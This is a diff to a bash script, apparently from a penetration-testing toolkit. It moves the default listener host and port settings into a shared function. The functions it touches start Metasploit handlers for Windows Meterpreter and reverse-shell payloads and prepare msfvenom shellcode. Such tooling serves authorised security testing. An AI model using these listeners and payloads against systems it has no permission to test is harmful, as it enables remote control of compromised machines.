@@ -1,10 +1,17 @@
 #!/bin/bash
 SCRIPTDIR=$(dirname "${BASH_SOURCE[0]}")
 
-
+set_msf_default_ports() {
+    if [[ -z $host_ip ]]; then
+        host_ip=$(get_host_ip)
+    fi
+    if [[ -z $host_port ]]; then
+        host_port=443
+    fi
+}
 start_msfconsole_meterpreter_listener() {
     echo "Starting Metasploit console..."
-    get_listener_command 443
+    set_msf_default_ports
     if ! pgrep -f "msfconsole" > /dev/null; then
         msfconsole -x "use exploit/multi/handler;set payload windows/meterpreter/reverse_tcp;set LHOST $host_ip;set LPORT $host_port;run;"
     fi
@@ -16,7 +23,8 @@ start_msfconsole_generic_listener() {
         payload=windows/shell/reverse_tcp
         echo "Payload not specified. Using default: $payload"
     fi
-    get_listener_command 443
+    set_msf_default_ports
+
     if ! pgrep -f "msfconsole" > /dev/null; then
         msfconsole -x "use exploit/multi/handler;set payload $payload;set LHOST $host_ip;set LPORT $host_port;run;"
     fi
@@ -40,12 +48,7 @@ start_msfconsole_rcfile() {
 }
 
 prepare_msfvenom() {
-    if [[ -z $host_port ]]; then
-        host_port=4444  # Default reverse shell port
-    fi
-    if [[ -z $host_ip ]]; then
-        host_ip=$(get_host_ip)
-    fi
+    set_msf_default_ports
     if [[ -z $payload_output ]]; then
         payload_output="shellcode.bin"
         echo "Output file not specified. Using default: $payload_output"
